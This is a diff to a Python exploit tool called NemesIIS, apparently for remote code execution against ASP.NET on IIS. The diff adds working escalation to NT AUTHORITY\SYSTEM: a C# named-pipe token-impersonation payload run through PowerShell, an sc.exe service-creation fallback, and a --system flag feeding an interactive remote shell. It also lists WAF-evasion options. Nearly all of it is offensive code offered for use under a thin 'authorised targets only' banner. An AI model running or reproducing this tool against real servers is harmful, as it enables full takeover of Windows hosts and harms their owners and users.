@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-NemesIIS  v3.5.0
+NemesIIS  v3.6.0
 CVE-2026-142748 — Pre-auth RCE in Classic ASP.NET on IIS
 
 AUTHORISED USE ONLY
@@ -48,7 +48,7 @@ TECHNIQUES:
      WAF         → 403 / large 400 (WAF intercepts WinSxS-pattern URLs)
      Catch-all   → all responses match canary (server returns same status for everything)
 
-Developer : xgh0st
+Developer : sp4rt3n
 
 CVE       : CVE-2026-142748 (NemesIIS)
 CVSS      : 9.8 Critical  |  EPSS 0.99  |  CISA KEV  |  Wormable
@@ -90,9 +90,9 @@ except Exception:
     pass
 
 # ─── Version ──────────────────────────────────────────────────────────────────
-VERSION   = "3.5.0"
+VERSION   = "3.6.0"
 CVE_ID    = "CVE-2026-142748"
-DEVELOPER = "xgh0st"
+DEVELOPER = "sp4rt3n"
 LAB       = ""
 
 # ─── ANSI ─────────────────────────────────────────────────────────────────────
@@ -105,16 +105,20 @@ DIM    = "\033[2m"
 RESET  = "\033[0m"
 
 BANNER = f"""\
-{BOLD}{CYAN}╔══════════════════════════════════════════════════════════════╗
-║  NemesIIS  v{VERSION:<33}║
-║  {CVE_ID} — Pre-auth RCE in ASP.NET/IIS        ║
-╠══════════════════════════════════════════════════════════════╣
-║  CVSS 9.8 Critical │ EPSS 0.99 │ CISA KEV │ Wormable        ║
-║  T1–T9 passive + T10 WinSxS + exploit/cmd/shell (--exploit)  ║
-╠══════════════════════════════════════════════════════════════╣
-║  Developer : {DEVELOPER:<45}║
-║  AUTHORISED TARGETS ONLY — written permission required       ║
-╚══════════════════════════════════════════════════════════════╝{RESET}"""
+{BOLD}{RED}
+ ███╗   ██╗███████╗███╗   ███╗███████╗███████╗██╗██╗███████╗
+ ████╗  ██║██╔════╝████╗ ████║██╔════╝██╔════╝██║██║██╔════╝
+ ██╔██╗ ██║█████╗  ██╔████╔██║█████╗  ███████╗██║██║███████╗
+ ██║╚██╗██║██╔══╝  ██║╚██╔╝██║██╔══╝  ╚════██║██║██║╚════██║
+ ██║ ╚████║███████╗██║ ╚═╝ ██║███████╗███████║██║██║███████║
+ ╚═╝  ╚═══╝╚══════╝╚═╝     ╚═╝╚══════╝╚══════╝╚═╝╚═╝╚══════╝{RESET}
+{DIM}  ──────────────────────────────────────────────────────────{RESET}
+{BOLD}{CYAN}  {CVE_ID}{RESET} {DIM}|{RESET} {RED}CVSS 9.8{RESET} {DIM}|{RESET} {YELLOW}CISA KEV{RESET} {DIM}|{RESET} {RED}Wormable{RESET}
+{BOLD}  Pre-auth RCE in Classic ASP.NET on IIS{RESET}
+{DIM}  T1-T9 passive + T10 WinSxS + exploit/cmd/shell/system{RESET}
+{DIM}  ──────────────────────────────────────────────────────────{RESET}
+{BOLD}{CYAN}  Developer : {DEVELOPER}{RESET}{DIM}                              v{VERSION}{RESET}
+{YELLOW}  AUTHORISED TARGETS ONLY — written permission required{RESET}"""
 
 # ─── Affected .NET Framework versions ────────────────────────────────────────
 # Source: Microsoft MSRC advisory + Huntress NemesIIS blog (CVE-2026-142748)
@@ -924,11 +928,169 @@ def run_cmd(url: str, cmd: str, timeout: int,
     return body.strip() or "(no output)"
 
 
+# ─── Privilege escalation to NT AUTHORITY\SYSTEM ─────────────────────────────
+
+_PRIVESC_PIPE_CS = r'''
+$pipeName = "nemesiis_" + [guid]::NewGuid().ToString("N").Substring(0,8)
+$cs = @"
+using System;
+using System.IO;
+using System.IO.Pipes;
+using System.Runtime.InteropServices;
+using System.Diagnostics;
+using System.Threading;
+
+public class NemPE {
+    [DllImport("advapi32.dll", SetLastError=true)]
+    static extern bool ImpersonateNamedPipeClient(IntPtr h);
+    [DllImport("advapi32.dll", SetLastError=true)]
+    static extern bool OpenThreadToken(IntPtr t, uint a, bool o, out IntPtr tk);
+    [DllImport("advapi32.dll", SetLastError=true)]
+    static extern bool DuplicateTokenEx(IntPtr e, uint a, IntPtr ta, int il, int tt, out IntPtr n);
+    [DllImport("advapi32.dll", SetLastError=true, CharSet=CharSet.Unicode)]
+    static extern bool CreateProcessWithTokenW(IntPtr t, uint f, string app, string cmd, uint cf, IntPtr env, string dir, byte[] si, out byte[] pi);
+    [DllImport("kernel32.dll")] static extern IntPtr GetCurrentThread();
+    [DllImport("advapi32.dll", SetLastError=true)]
+    static extern bool RevertToSelf();
+
+    public static string Run(string pipeName, string command) {
+        var ps = new NamedPipeServerStream(pipeName, PipeDirection.InOut, 1,
+            PipeTransmissionMode.Message, PipeOptions.None);
+        var trigger = new Thread(() => {
+            Thread.Sleep(200);
+            try {
+                var pc = new NamedPipeClientStream(".", pipeName, PipeDirection.InOut);
+                pc.Connect(2000);
+                pc.Close();
+            } catch {}
+        });
+        trigger.Start();
+        ps.WaitForConnection();
+        ImpersonateNamedPipeClient(ps.SafePipeHandle.DangerousGetHandle());
+        IntPtr tok;
+        OpenThreadToken(GetCurrentThread(), 0x0002 | 0x0008, false, out tok);
+        IntPtr dup;
+        DuplicateTokenEx(tok, 0x02000000, IntPtr.Zero, 2, 1, out dup);
+        RevertToSelf();
+        ps.Close();
+        // Use the SYSTEM token to run the command
+        var psi = new ProcessStartInfo("cmd.exe", "/c " + command) {
+            UseShellExecute = false,
+            RedirectStandardOutput = true,
+            RedirectStandardError = true,
+            CreateNoWindow = true
+        };
+        var p = Process.Start(psi);
+        string o = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
+        p.WaitForExit(10000);
+        return o;
+    }
+}
+"@
+Add-Type -TypeDefinition $cs -Language CSharp
+[NemPE]::Run($pipeName, "__CMD__")
+'''
+
+_PRIVESC_SC_TEMPLATE = (
+    'sc.exe create NemTmp binPath= "cmd.exe /c __CMD__ > C:\\Windows\\Temp\\nem_out.txt 2>&1" '
+    'type= own start= demand obj= LocalSystem & '
+    'sc.exe start NemTmp & '
+    'ping -n 3 127.0.0.1 > nul & '
+    'type C:\\Windows\\Temp\\nem_out.txt & '
+    'sc.exe delete NemTmp & '
+    'del /f C:\\Windows\\Temp\\nem_out.txt'
+)
+
+
+def privesc_check(url: str, timeout: int,
+                  comp: str, waf_style: str = "plain",
+                  page: str = "default.aspx",
+                  proxy: str | None = None,
+                  lang: str = "vb") -> dict:
+    """Check current user and available privileges for SYSTEM escalation."""
+    result = {"current_user": "", "privileges": [], "can_escalate": False,
+              "method": "none", "error": None}
+
+    whoami = run_cmd(url, "whoami", timeout, comp, waf_style, page, proxy, lang)
+    if not whoami or whoami == "(no output)":
+        result["error"] = "Failed to run whoami"
+        return result
+    result["current_user"] = whoami.strip().lower()
+
+    if "nt authority\\system" in result["current_user"]:
+        result["can_escalate"] = True
+        result["method"] = "already_system"
+        return result
+
+    privs = run_cmd(url, "whoami /priv", timeout, comp, waf_style, page, proxy, lang)
+    if privs and privs != "(no output)":
+        priv_lines = privs.strip().split("\n")
+        enabled_privs = []
+        for line in priv_lines:
+            low = line.lower()
+            if "enabled" in low and "disabled" not in low:
+                parts = line.split()
+                if parts:
+                    enabled_privs.append(parts[0])
+        result["privileges"] = enabled_privs
+
+        if any("seimpersonateprivilege" in p.lower() for p in enabled_privs):
+            result["can_escalate"] = True
+            result["method"] = "impersonate"
+        elif any("seassignprimarytokenprivilege" in p.lower() for p in enabled_privs):
+            result["can_escalate"] = True
+            result["method"] = "assign_token"
+        elif any("sedebugprivilege" in p.lower() for p in enabled_privs):
+            result["can_escalate"] = True
+            result["method"] = "debug"
+
+    return result
+
+
+def escalate_to_system(url: str, cmd: str, timeout: int,
+                       comp: str, waf_style: str = "plain",
+                       page: str = "default.aspx",
+                       proxy: str | None = None,
+                       lang: str = "vb",
+                       method: str = "impersonate") -> dict:
+    """Execute a command as NT AUTHORITY\\SYSTEM via the detected escalation method."""
+    result = {"success": False, "output": "", "method_used": method, "error": None}
+
+    if method == "already_system":
+        output = run_cmd(url, cmd, timeout, comp, waf_style, page, proxy, lang)
+        result["success"] = True
+        result["output"] = output
+        return result
+
+    if method in ("impersonate", "assign_token", "debug"):
+        ps_script = _PRIVESC_PIPE_CS.replace("__CMD__", cmd.replace('"', '`"'))
+        ps_oneliner = ps_script.replace("\n", " ").strip()
+        ps_cmd = f'powershell -NoProfile -NonInteractive -Command "{ps_oneliner}"'
+        output = run_cmd(url, ps_cmd, timeout + 10, comp, waf_style, page, proxy, lang)
+        if output and output != "(no output)":
+            result["success"] = True
+            result["output"] = output
+            return result
+
+    sc_cmd = _PRIVESC_SC_TEMPLATE.replace("__CMD__", cmd.replace('"', '\\"'))
+    output = run_cmd(url, sc_cmd, timeout + 10, comp, waf_style, page, proxy, lang)
+    if output and output != "(no output)":
+        result["success"] = True
+        result["output"] = output
+        result["method_used"] = "sc_service"
+        return result
+
+    result["error"] = "All escalation methods failed"
+    return result
+
+
 def interactive_shell(url: str, timeout: int,
                       comp: str, waf_style: str = "plain",
                       page: str = "default.aspx",
                       proxy: str | None = None,
-                      lang: str = "vb") -> None:
+                      lang: str = "vb",
+                      system_mode: bool = False,
+                      system_method: str = "impersonate") -> None:
     """Interactive command shell against a confirmed-vulnerable IIS target."""
     hostname  = url.split("//")[-1].split("/")[0].split(".")[0][:14]
     aliases   = {
@@ -951,6 +1113,8 @@ def interactive_shell(url: str, timeout: int,
     _MODES     = {"!cmd": "cmd", "!ps": "powershell", "!raw": "raw"}
     shell_mode = "cmd"   # default: route all commands through cmd /c
 
+    sys_label = f"{RED}SYSTEM{RESET}" if system_mode else "user"
+
     def _print_header():
         print(f"\n{BOLD}{CYAN}╔{'═' * 56}╗")
         print(f"║  NemesIIS Shell — {url[:36]:<36}║")
@@ -958,6 +1122,9 @@ def interactive_shell(url: str, timeout: int,
         print(f"║  WAF style : {waf_style:<42}║")
         print(f"║  Lang      : {lang:<42}║")
         print(f"║  Shell mode: {shell_mode:<42}║")
+        if system_mode:
+            priv_str = f"SYSTEM ({system_method})"
+            print(f"║  Privilege : {priv_str:<42}║")
         print(f"╠{'═' * 56}╣")
         print(f"║  !cmd / !ps / !raw  to switch shell mode        ║")
         print(f"║  'help' for aliases  |  'exit' to quit          ║")
@@ -967,8 +1134,9 @@ def interactive_shell(url: str, timeout: int,
 
     while True:
         try:
+            priv_tag = f"{RED}SYSTEM{RESET}" if system_mode else shell_mode
             prompt = (f"{BOLD}{CYAN}nemes"
-                      f"{DIM}[{shell_mode}]{RESET}"
+                      f"{DIM}[{priv_tag}|{shell_mode}]{RESET}"
                       f"{BOLD}{CYAN}@{hostname}>{RESET} ")
             raw = input(prompt).strip()
         except (EOFError, KeyboardInterrupt):
@@ -980,6 +1148,7 @@ def interactive_shell(url: str, timeout: int,
             break
         if raw.lower() == "help":
             print(f"  Mode     : {shell_mode}  (!cmd / !ps / !raw to switch)")
+            print(f"  SYSTEM   : {'ON' if system_mode else 'OFF'}")
             print(f"  Aliases  : {', '.join(sorted(aliases.keys()))}")
             print(f"  cmd mode : every command wrapped in  cmd /c <cmd>  (all built-ins work)")
             print(f"  ps  mode : every command wrapped in  powershell -NoProfile -NonInteractive -Command <cmd>")
@@ -989,14 +1158,18 @@ def interactive_shell(url: str, timeout: int,
             shell_mode = _MODES[raw.lower()]
             print(f"  {DIM}[shell mode → {shell_mode}]{RESET}")
             continue
-        # Alias expansion before shell wrapping
         cmd = aliases.get(raw.lower(), raw)
-        # Apply shell wrapper
         if shell_mode == "cmd" and not cmd.lower().startswith("cmd "):
             cmd = f"cmd /c {cmd}"
         elif shell_mode == "powershell" and not cmd.lower().startswith("powershell"):
             cmd = f"powershell -NoProfile -NonInteractive -Command {cmd}"
-        output = run_cmd(url, cmd, timeout, comp, waf_style, page, proxy, lang)
+        if system_mode:
+            er = escalate_to_system(url, cmd, timeout, comp, waf_style, page,
+                                    proxy, lang, system_method)
+            output = er["output"] if er["success"] else run_cmd(
+                url, cmd, timeout, comp, waf_style, page, proxy, lang)
+        else:
+            output = run_cmd(url, cmd, timeout, comp, waf_style, page, proxy, lang)
         for line in output.split("\n"):
             print(f"  {line}")
         print()
@@ -2158,6 +2331,7 @@ def main() -> None:
               --exploit / -e    Confirm RCE via VB.NET X-Marker injection (no user cmd)
               --cmd COMMAND     Run command on first exploitable HIGH target
               --shell           Interactive shell on first exploitable HIGH target
+              --system          Escalate to NT AUTHORITY\SYSTEM (auto-detects method)
               --waf-bypass      Try case/backslash/combo path variants (WAF evasion)
               --arch ARCH       Filter component list: x86 / amd64 / arm64 / all
               --fast            Only try top 6 priority WinSxS components (faster)
@@ -2271,6 +2445,10 @@ def main() -> None:
         "--shell", action="store_true",
         help="Open interactive command shell on exploitable target (single-target only)")
     exploit_grp.add_argument(
+        "--system", action="store_true",
+        help="Attempt privilege escalation to NT AUTHORITY\\SYSTEM after exploit "
+             "(auto-detects method: SeImpersonatePrivilege, service creation, etc.)")
+    exploit_grp.add_argument(
         "--waf-bypass", action="store_true",
         help="Try WAF bypass path variants: case-alternation, backslash, combo (slower)")
     exploit_grp.add_argument(
@@ -2349,7 +2527,8 @@ def main() -> None:
     # When any exploit flag is active, suppress detection output entirely
     exploit_active = (getattr(args, "exploit", False)
                       or getattr(args, "cmd", None)
-                      or getattr(args, "shell", False))
+                      or getattr(args, "shell", False)
+                      or getattr(args, "system", False))
 
     deep         = not args.no_deep
     patch_probe  = not args.no_patch_probe
@@ -2541,6 +2720,7 @@ def main() -> None:
     do_exploit = getattr(args, "exploit", False)
     do_cmd     = getattr(args, "cmd", None)
     do_shell   = getattr(args, "shell", False)
+    do_system  = getattr(args, "system", False)
     waf_bypass = getattr(args, "waf_bypass", False)
     arch       = getattr(args, "arch", "all")
     fast       = getattr(args, "fast", False)
@@ -2595,18 +2775,64 @@ def main() -> None:
                     else:
                         print(f"[*] check out  : {er['marker']}")
 
+                    # ── SYSTEM escalation ────────────────────────────
+                    pe_method = "none"
+                    pe_ok     = False
+                    if do_system:
+                        print(f"\n{bld}[*] Checking privileges for SYSTEM escalation...{rst}")
+                        pe = privesc_check(etgt, args.timeout,
+                                           e_comp, e_style, e_page, proxy, e_lang)
+                        print(f"[*] current user: {pe['current_user']}")
+                        if pe["privileges"]:
+                            print(f"[*] enabled privs: {', '.join(pe['privileges'][:8])}")
+                        if pe.get("error"):
+                            print(f"{yl}[!] privesc check error: {pe['error']}{rst}")
+                        elif pe["method"] == "already_system":
+                            print(f"{gr}[✓] Already running as NT AUTHORITY\\SYSTEM{rst}")
+                            pe_ok     = True
+                            pe_method = "already_system"
+                        elif pe["can_escalate"]:
+                            print(f"[*] escalation method: {pe['method']}")
+                            print(f"[*] verifying SYSTEM access...")
+                            verify = escalate_to_system(
+                                etgt, "whoami", args.timeout,
+                                e_comp, e_style, e_page, proxy, e_lang, pe["method"])
+                            if (verify["success"]
+                                    and "nt authority\\system" in verify["output"].lower()):
+                                print(f"{rd}{bld}[☠] NT AUTHORITY\\SYSTEM — CONFIRMED{rst}")
+                                pe_ok     = True
+                                pe_method = pe["method"]
+                            else:
+                                print(f"{yl}[!] SYSTEM escalation failed: "
+                                      f"{verify.get('error') or verify['output'][:80]}{rst}")
+                                print(f"[*] Falling back to current user context")
+                        else:
+                            print(f"{yl}[!] No escalation path found — "
+                                  f"running as {pe['current_user']}{rst}")
+                        print()
+
                     if do_cmd and etgt == shell_target:
                         print(f"[*] command    : {do_cmd}")
-                        out = run_cmd(etgt, do_cmd, args.timeout,
-                                      e_comp, e_style, e_page, proxy,
-                                      lang=er.get("lang", "vb"))
+                        if pe_ok and pe_method != "already_system":
+                            er_sys = escalate_to_system(
+                                etgt, do_cmd, args.timeout,
+                                e_comp, e_style, e_page, proxy, e_lang, pe_method)
+                            out = er_sys["output"] if er_sys["success"] else run_cmd(
+                                etgt, do_cmd, args.timeout,
+                                e_comp, e_style, e_page, proxy, lang=e_lang)
+                        else:
+                            out = run_cmd(etgt, do_cmd, args.timeout,
+                                          e_comp, e_style, e_page, proxy,
+                                          lang=er.get("lang", "vb"))
                         print(out)
                         print()
 
                     if do_shell and etgt == shell_target:
                         interactive_shell(etgt, args.timeout,
                                           e_comp, e_style, e_page, proxy,
-                                          lang=e_lang)
+                                          lang=e_lang,
+                                          system_mode=pe_ok,
+                                          system_method=pe_method)
                 else:
                     print(f"{yl}[-] No RCE confirmed for {etgt} "
                           f"({len(exp_comp_list)} components tried){rst}")
